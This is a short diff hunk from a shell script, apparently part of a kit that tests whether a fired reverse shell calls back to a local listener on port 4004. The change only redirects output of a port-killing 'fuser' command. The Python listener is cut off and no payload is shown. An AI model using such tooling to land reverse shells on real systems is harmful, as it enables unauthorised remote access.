@@ -7,7 +7,7 @@ set -u
 KIT="$(cd "$(dirname "$0")/.." && pwd)"; . "$KIT/config.sh"
 
 marker(){  # 0 if a shell dials :4004 within 12s of firing the reverse-shell
-  sudo fuser -k "${PORT}/tcp" 2>/dev/null; sleep 1
+  sudo fuser -k "${PORT}/tcp" >/dev/null 2>&1; sleep 1
   ( PPORT="$PORT" python3 -I - <<'PY'
 import socket,os,sys,time
 port=int(os.environ.get("PPORT","4004"))
